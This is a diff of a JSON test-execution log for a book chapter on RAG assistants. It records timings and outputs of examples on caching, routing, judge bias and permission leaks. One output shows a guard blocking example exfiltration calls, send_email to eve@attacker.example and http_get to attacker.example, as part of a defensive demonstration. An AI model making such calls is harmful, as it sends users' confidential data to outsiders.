@@ -1591,12 +1591,12 @@
  },
  {
   "file": "chapters/88-llm-products-rag-assistants.md",
-  "python_fences": 9,
+  "python_fences": 11,
   "interpreter": "/home/agjaci-iit.local/miniconda3/envs/ss/bin/python",
-  "python_code_sha256": "05a18bb3d648bfd29b70f8a116e23a8367f785892b2b68411958685be07f0586",
+  "python_code_sha256": "d8d19bfd8f34dc68d5e7d275c9213e13938ccc9fa897a48fbafb52e011652e0a",
   "execution": {
    "status": "pass",
-   "seconds": 3.1,
+   "seconds": 3.6,
    "blocks": [
     {
      "block": 1,
@@ -1607,31 +1607,31 @@
     {
      "block": 2,
      "status": "pass",
-     "seconds": 0.04,
+     "seconds": 0.06,
      "stdout": "TTL 60 min                        : unauthorized answers per revocation 15.031 (r x mean window 15.031); P(at least one) 0.967\nTTL 5 min                         : unauthorized answers per revocation 1.250 (r x mean window 1.249); P(at least one) 0.633\ninvalidation, lag ~ Exp(mean 5 s) : unauthorized answers per revocation 0.043 (r x mean window 0.042); P(at least one) 0.041\n"
     },
     {
      "block": 3,
      "status": "pass",
-     "seconds": 1.12,
+     "seconds": 1.1,
      "stdout": "send_email(to=alice@corp.example, body=Q3 revenue summary ...): allowed\nsend_email(to=eve@attacker.example, body=Q3 revenue summary ...): blocked: tainted to\nhttp_get(url=https://attacker.example): blocked: tainted url\nspread of attack difficulty 0.0: per-detector miss 0.200, all three miss 0.0082 (independent product 0.0080)\nspread of attack difficulty 1.5: per-detector miss 0.200, all three miss 0.0401 (independent product 0.0080)\nspread of attack difficulty 3.0: per-detector miss 0.200, all three miss 0.0868 (independent product 0.0080)\n"
     },
     {
      "block": 4,
      "status": "pass",
-     "seconds": 0.01,
-     "stdout": "always small: accuracy 0.548, cost 1.0; always large: accuracy 0.820, cost 10.0\nthreshold 0.3: escalate 0.337, cost 4.37, accuracy 0.783 (random routing at the same cost 0.641); accepted answers correct 0.791\nthreshold 0.4: escalate 0.469, cost 5.69, accuracy 0.838 (random routing at the same cost 0.675); accepted answers correct 0.892\nthreshold 0.5: escalate 0.609, cost 7.09, accuracy 0.854 (random routing at the same cost 0.714); accepted answers correct 0.955\nthreshold 0.6: escalate 0.756, cost 8.56, accuracy 0.845 (random routing at the same cost 0.753); accepted answers correct 0.984\n"
-    },
-    {
-     "block": 5,
-     "status": "pass",
      "seconds": 0.05,
      "stdout": "threshold 0.80: correct hits 0.349, wrong hits 0.1189 (precision 0.746)\nthreshold 0.82: correct hits 0.348, wrong hits 0.0865 (precision 0.801)\nthreshold 0.84: correct hits 0.333, wrong hits 0.0574 (precision 0.853)\nthreshold 0.86: correct hits 0.283, wrong hits 0.0341 (precision 0.893)\nthreshold 0.88: correct hits 0.188, wrong hits 0.0172 (precision 0.916)\nthreshold 0.90: correct hits 0.068, wrong hits 0.0067 (precision 0.910)\nthreshold 0.92: correct hits 0.000, wrong hits 0.0016 (precision 0.000)\nthreshold 0.94: correct hits 0.000, wrong hits 0.0001 (precision 0.000)\nerror cost    5: best threshold 0.86, net saving per request 0.113, correct hits 0.283, wrong hits 0.0341\nerror cost   20: no threshold has positive value: disable the cache\n"
     },
     {
+     "block": 5,
+     "status": "pass",
+     "seconds": 0.01,
+     "stdout": "always small: accuracy 0.548, cost 1.0; always large: accuracy 0.820, cost 10.0\nthreshold 0.3: escalate 0.337, cost 4.37, accuracy 0.783 (random routing at the same cost 0.641); accepted answers correct 0.791\nthreshold 0.4: escalate 0.469, cost 5.69, accuracy 0.838 (random routing at the same cost 0.675); accepted answers correct 0.892\nthreshold 0.5: escalate 0.609, cost 7.09, accuracy 0.854 (random routing at the same cost 0.714); accepted answers correct 0.955\nthreshold 0.6: escalate 0.756, cost 8.56, accuracy 0.845 (random routing at the same cost 0.753); accepted answers correct 0.984\n"
+    },
+    {
      "block": 6,
      "status": "pass",
-     "seconds": 1.77,
+     "seconds": 1.76,
      "stdout": "true win rate 0.58; raw judge rate 0.609 +/- 0.021; expected raw rate 0.598; corrected 0.596, bootstrap 95% interval [0.499, 0.681]\ncoverage of the true win rate over 300 studies: raw interval 0.610, corrected bootstrap 0.940\n"
     },
     {
@@ -1651,10 +1651,22 @@
      "status": "pass",
      "seconds": 0.01,
      "stdout": "true B win rate 0.55; judge with A always first: 0.450; averaged over both orders: 0.534\n"
+    },
+    {
+     "block": 10,
+     "status": "pass",
+     "seconds": 0.48,
+     "stdout": "fetch   10: readable chunks left  0.20, queries with at least 10: 0.000\nfetch  100: readable chunks left  2.06, queries with at least 10: 0.000\nfetch  500: readable chunks left 10.49, queries with at least 10: 0.605\nfetch 1000: readable chunks left 20.74, queries with at least 10: 1.000\noutdated policy used: by similarity alone 0.525, with a validity filter 0.000\none threshold: cache used for 0.241 of the requests, wrong answers 0.0102\none per entry: cache used for 0.455 of the requests, wrong answers 0.0026\n"
+    },
+    {
+     "block": 11,
+     "status": "pass",
+     "seconds": 0.06,
+     "stdout": "all small examples of this chapter: passed\n"
     }
    ],
    "fragments": 0,
-   "stdout_tail": "TTL 60 min                        : unauthorized answers per revocation 15.031 (r x mean window 15.031); P(at least one) 0.967\nTTL 5 min                         : unauthorized answers per revocation 1.250 (r x mean window 1.249); P(at least one) 0.633\ninvalidation, lag ~ Exp(mean 5 s) : unauthorized answers per revocation 0.043 (r x mean window 0.042); P(at least one) 0.041\nsend_email(to=alice@corp.example, body=Q3 revenue summary ...): allowed\nsend_email(to=eve@attacker.example, body=Q3 revenue summary ...): blocked: tainted to\nhttp_get(url=https://attacker.example): blocked: tainted url\nspread of attack difficulty 0.0: per-detector miss 0.200, all three miss 0.0082 (independent product 0.0080)\nspread of attack difficulty 1.5: per-detector miss 0.200, all three miss 0.0401 (independent product 0.0080)\nspread of attack difficulty 3.0: per-detector miss 0.200, all three miss 0.0868 (independent product 0.0080)\nalways small: accuracy 0.548, cost 1.0; always large: accuracy 0.820, cost 10.0\nthreshold 0.3: escalate 0.337, cost 4.37, accuracy 0.783 (random routing at the same cost 0.641); accepted answers correct 0.791\nthreshold 0.4: escalate 0.469, cost 5.69, accuracy 0.838 (random routing at the same cost 0.675); accepted answers correct 0.892\nthreshold 0.5: escalate 0.609, cost 7.09, accuracy 0.854 (random routing at the same cost 0.714); accepted answers correct 0.955\nthreshold 0.6: escalate 0.756, cost 8.56, accuracy 0.845 (random routing at the same cost 0.753); accepted answers correct 0.984\nthreshold 0.80: correct hits 0.349, wrong hits 0.1189 (precision 0.746)\nthreshold 0.82: correct hits 0.348, wrong hits 0.0865 (precision 0.801)\nthreshold 0.84: correct hits 0.333, wrong hits 0.0574 (precision 0.853)\nthreshold 0.86: correct hits 0.283, wrong hits 0.0341 (precision 0.893)\nthreshold 0.88: correct hits 0.188, wrong hits 0.0172 (precision 0.916)\nthreshold 0.90: correct hits 0.068, wrong hits 0.0067 (precision 0.910)\nthreshold 0.92: correct hits 0.000, wrong hits 0.0016 (precision 0.000)\nthreshold 0.94: correct hits 0.000, wrong hits 0.0001 (precision 0.000)\nerror cost    5: best threshold 0.86, net saving per request 0.113, correct hits 0.283, wrong hits 0.0341\nerror cost   20: no threshold has positive value: disable the cache\ntrue win rate 0.58; raw judge rate 0.609 +/- 0.021; expected raw rate 0.598; corrected 0.596, bootstrap 95% interval [0.499, 0.681]\ncoverage of the true win rate over 300 studies: raw interval 0.610, corrected bootstrap 0.940\ncache keyed by (tenant, question): 3980 of 14053 answers to users without access used confidential documents\ncache keyed by (tenant, permission fingerprint, question): 0 of 13975 answers to users without access used confidential documents\ntop-by-score: 4 chunks, value 3.36; greedy per token with dedup: 10 chunks, value 4.75\ntrue B win rate 0.55; judge with A always first: 0.450; averaged over both orders: 0.534\n",
+   "stdout_tail": "attacker.example, body=Q3 revenue summary ...): blocked: tainted to\nhttp_get(url=https://attacker.example): blocked: tainted url\nspread of attack difficulty 0.0: per-detector miss 0.200, all three miss 0.0082 (independent product 0.0080)\nspread of attack difficulty 1.5: per-detector miss 0.200, all three miss 0.0401 (independent product 0.0080)\nspread of attack difficulty 3.0: per-detector miss 0.200, all three miss 0.0868 (independent product 0.0080)\nthreshold 0.80: correct hits 0.349, wrong hits 0.1189 (precision 0.746)\nthreshold 0.82: correct hits 0.348, wrong hits 0.0865 (precision 0.801)\nthreshold 0.84: correct hits 0.333, wrong hits 0.0574 (precision 0.853)\nthreshold 0.86: correct hits 0.283, wrong hits 0.0341 (precision 0.893)\nthreshold 0.88: correct hits 0.188, wrong hits 0.0172 (precision 0.916)\nthreshold 0.90: correct hits 0.068, wrong hits 0.0067 (precision 0.910)\nthreshold 0.92: correct hits 0.000, wrong hits 0.0016 (precision 0.000)\nthreshold 0.94: correct hits 0.000, wrong hits 0.0001 (precision 0.000)\nerror cost    5: best threshold 0.86, net saving per request 0.113, correct hits 0.283, wrong hits 0.0341\nerror cost   20: no threshold has positive value: disable the cache\nalways small: accuracy 0.548, cost 1.0; always large: accuracy 0.820, cost 10.0\nthreshold 0.3: escalate 0.337, cost 4.37, accuracy 0.783 (random routing at the same cost 0.641); accepted answers correct 0.791\nthreshold 0.4: escalate 0.469, cost 5.69, accuracy 0.838 (random routing at the same cost 0.675); accepted answers correct 0.892\nthreshold 0.5: escalate 0.609, cost 7.09, accuracy 0.854 (random routing at the same cost 0.714); accepted answers correct 0.955\nthreshold 0.6: escalate 0.756, cost 8.56, accuracy 0.845 (random routing at the same cost 0.753); accepted answers correct 0.984\ntrue win rate 0.58; raw judge rate 0.609 +/- 0.021; expected raw rate 0.598; corrected 0.596, bootstrap 95% interval [0.499, 0.681]\ncoverage of the true win rate over 300 studies: raw interval 0.610, corrected bootstrap 0.940\ncache keyed by (tenant, question): 3980 of 14053 answers to users without access used confidential documents\ncache keyed by (tenant, permission fingerprint, question): 0 of 13975 answers to users without access used confidential documents\ntop-by-score: 4 chunks, value 3.36; greedy per token with dedup: 10 chunks, value 4.75\ntrue B win rate 0.55; judge with A always first: 0.450; averaged over both orders: 0.534\nfetch   10: readable chunks left  0.20, queries with at least 10: 0.000\nfetch  100: readable chunks left  2.06, queries with at least 10: 0.000\nfetch  500: readable chunks left 10.49, queries with at least 10: 0.605\nfetch 1000: readable chunks left 20.74, queries with at least 10: 1.000\noutdated policy used: by similarity alone 0.525, with a validity filter 0.000\none threshold: cache used for 0.241 of the requests, wrong answers 0.0102\none per entry: cache used for 0.455 of the requests, wrong answers 0.0026\nall small examples of this chapter: passed\n",
    "stderr_tail": ""
   }
  },
